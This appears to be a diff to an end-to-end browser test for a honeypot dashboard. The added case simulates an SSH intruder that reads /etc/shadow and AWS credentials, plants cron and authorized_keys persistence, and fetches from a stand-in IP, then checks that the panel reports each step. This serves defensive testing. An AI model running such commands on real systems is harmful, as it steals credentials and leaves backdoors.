@@ -395,6 +395,24 @@ def main():
         if a.shots:
             c.shot(os.path.join(a.shots, "4-telemetria.png"))
 
+        # ── casos: un atacante entra por SSH de verdad, lee un señuelo y deja persistencia; el panel lo cuenta en palabras ──
+        hs = HoneySession(ssh_port)
+        if check("un atacante entra por SSH al señuelo", hs.open()):
+            hs.run("cat /etc/shadow"); hs.run("cat /root/.aws/credentials"); hs.run("echo '* * * * * /tmp/x' >> /etc/crontabs/root"); hs.run("mkdir -p /root/.ssh; echo 'ssh-ed25519 AAAA x' >> /root/.ssh/authorized_keys"); hs.run("wget -T 2 -q http://203.0.113.9/x")
+            time.sleep(1); hs.close()
+        row = "[...document.querySelectorAll('#case-rows tr')].find(tr => /SSH/.test(tr.textContent) && +tr.children[8].textContent > 0)"
+        check("«Casos» tiene su renglon, con los señuelos que leyo", wait_for(lambda: c.js("!!" + row), 60))
+        c.js(row + ".querySelector('button').click()")
+        told = lambda: c.js("[...document.querySelectorAll('#case-story li')].map(li => li.textContent).join('\\n')") or ""
+        check("y al abrirlo cuenta que leyo /etc/shadow", wait_for(lambda: "/etc/shadow" in told(), 20), told()[:400])
+        check("que dejo persistencia, con el cron de Alpine y con su clave", wait_for(lambda: all("dejó persistencia en " + p in told() for p in ("/etc/crontabs/root", "/root/.ssh/authorized_keys")), 20), told()[:400])
+        check("y su sesion, cortada de golpe, figura terminada", wait_for(lambda: "terminó" in (c.js(row + ".textContent") or ""), 40))
+        check("y que quiso salir a 203.0.113.9", wait_for(lambda: "203.0.113.9" in told(), 20), told()[:400])
+        check("la historia es texto: ningun renglon tiene HTML adentro de sus celdas", c.js("[...document.querySelectorAll('#case-story li span')].every(x => x.children.length === 0)"))
+        if a.shots:
+            c.js("document.getElementById('case-panel').scrollIntoView()"); time.sleep(0.5)
+            c.shot(os.path.join(a.shots, "4b-casos.png"))
+
         # ── la pagina no rompio nada ──
         c.drain()
         errs = []
@@ -436,7 +454,8 @@ def main():
             c.shot(os.path.join(a.shots, "5-flota.png"))
         # su propia pagina: el nombre, el estado y el panel del guest son LOS DE ESA instancia
         c.js("[...document.querySelectorAll('#fleet-table tbody a')].find(x => x.textContent === 'uigate').click()")
-        wait_for(lambda: c.js("document.getElementById('vm-name').textContent") == "uigate", 20)
+        # el clic navega: hasta que la pagina nueva este, ese elemento no existe
+        wait_for(lambda: c.js("(document.getElementById('vm-name') || {}).textContent") == "uigate", 20)
         check("Fase 8 · el enlace de la fila abre la pagina de ESA instancia (?instance=uigate): su nombre y su estado",
               c.js("document.getElementById('vm-name').textContent") == "uigate" and wait_for(lambda: c.js("document.getElementById('state').textContent") == "running", 20),
               (c.js("location.search"), c.js("document.getElementById('vm-name').textContent"), c.js("document.getElementById('state').textContent")))
